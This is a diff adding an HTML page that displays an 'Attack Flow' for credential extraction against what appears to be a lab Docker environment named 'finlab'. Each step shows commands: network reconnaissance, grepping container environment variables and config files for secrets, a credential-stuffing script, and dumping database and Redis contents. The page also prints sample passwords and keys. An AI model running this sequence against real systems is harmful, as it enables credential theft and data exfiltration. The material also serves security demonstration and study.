@@ -1,0 +1,76 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <style>
+    body { font-family: 'Consolas', 'Courier New', monospace; background: #0c0c0c; color: #00ff00; padding: 20px; }
+    .title { color: #fff; font-size: 22px; border-bottom: 2px solid #00ff00; padding-bottom: 10px; margin-bottom: 20px; }
+    .flow { margin: 20px 0; }
+    .step { background: #1a1a1a; padding: 15px; margin: 10px 0; border-left: 4px solid #88ffff; }
+    .step-num { color: #88ffff; font-weight: bold; margin-bottom: 5px; }
+    .step-cmd { color: #888; margin: 5px 0; }
+    .step-result { color: #00ff00; margin: 5px 0; }
+    .arrow { text-align: center; color: #888; font-size: 20px; margin: 10px 0; }
+    .success-box { background: #1a2a1a; padding: 10px; border: 1px solid #00ff00; margin: 10px 0; }
+  </style>
+</head>
+<body>
+  <div class="title">⚔️ Attack Flow - Credential Extraction</div>
+  
+  <div class="flow">
+    <div class="step">
+      <div class="step-num">Step 1: Docker Network Reconnaissance</div>
+      <div class="step-cmd">$ docker network inspect finlab_network | grep IPv4</div>
+      <div class="step-result">[+] Found 30 containers on 10.10.10.0/24</div>
+      <div class="step-result">[+] Found 20 containers on 10.77.10.0/24</div>
+    </div>
+    
+    <div class="arrow">↓</div>
+    
+    <div class="step">
+      <div class="step-num">Step 2: Environment Variable Extraction</div>
+      <div class="step-cmd">$ docker exec finlab-db env | grep -i pass</div>
+      <div class="step-result">[+] POSTGRES_PASSWORD=finlab1234</div>
+      <div class="step-cmd">$ docker exec finlab-gateway env | grep -i key</div>
+      <div class="step-result">[+] FL_API_EXT_KEY=fl-api-ext-q7r9s1t3v5w7x9y1z3a5b7c9d1e3f5g7</div>
+    </div>
+    
+    <div class="arrow">↓</div>
+    
+    <div class="step">
+      <div class="step-num">Step 3: Config File Parsing</div>
+      <div class="step-cmd">$ docker exec finlab-app cat /app/config/database.yml</div>
+      <div class="step-result">[+] Found: password: finlab1234</div>
+      <div class="step-cmd">$ docker exec finlab-ldap cat /etc/ldap/secret.key</div>
+      <div class="step-result">[+] Found: fl-sk-a3b7c9d2e5f8g1h4j6k8m0n2p4q7r9s1t3v5w8x0y2z4</div>
+    </div>
+    
+    <div class="arrow">↓</div>
+    
+    <div class="step">
+      <div class="step-num">Step 4: Credential Testing</div>
+      <div class="step-cmd">$ python stuffer.py --mode postgres --target localhost:5433 --creds discovered_creds.txt</div>
+      <div class="success-box">
+        ✅ SUCCESS: finlab:finlab1234<br>
+        ✅ Database: finlab<br>
+        ✅ Access: FULL
+      </div>
+    </div>
+    
+    <div class="arrow">↓</div>
+    
+    <div class="step">
+      <div class="step-num">Step 5: Data Extraction</div>
+      <div class="step-cmd">$ docker exec finlab-db psql -U finlab -d finlab -c "SELECT * FROM users LIMIT 5;"</div>
+      <div class="step-result">[+] Extracted 150 user records</div>
+      <div class="step-cmd">$ docker exec finlab-redis redis-cli --scan</div>
+      <div class="step-result">[+] Extracted 45 cache keys</div>
+    </div>
+  </div>
+  
+  <div class="success-box" style="text-align: center; font-size: 18px;">
+    🎯 RESULT: 2 Direct Compromises + 20+ Credentials Extracted
+  </div>
+</body>
+</html>
